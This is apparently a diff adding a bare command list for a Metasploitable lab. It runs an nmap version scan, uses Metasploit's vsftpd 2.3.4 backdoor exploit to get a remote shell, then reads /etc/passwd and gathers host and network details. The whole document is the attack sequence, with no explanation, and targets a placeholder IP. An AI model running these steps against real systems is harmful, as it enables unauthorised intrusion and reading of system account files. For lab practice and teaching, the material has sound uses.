@@ -1,0 +1,19 @@
+nmap -sV -A <Metasploitable_IP> 
+search vsftpd 
+use exploit/unix/ftp/vsftpd_234_backdoor 
+set RHOST <Metasploitable_IP> 
+exploit
+ 
+options
+sessions –i 1
+ 
+Shell
+ls
+mkdir dvs
+cd ..
+cd ..
+ls
+pwd
+cat/etc/passwd
+ifconfig
+hostname
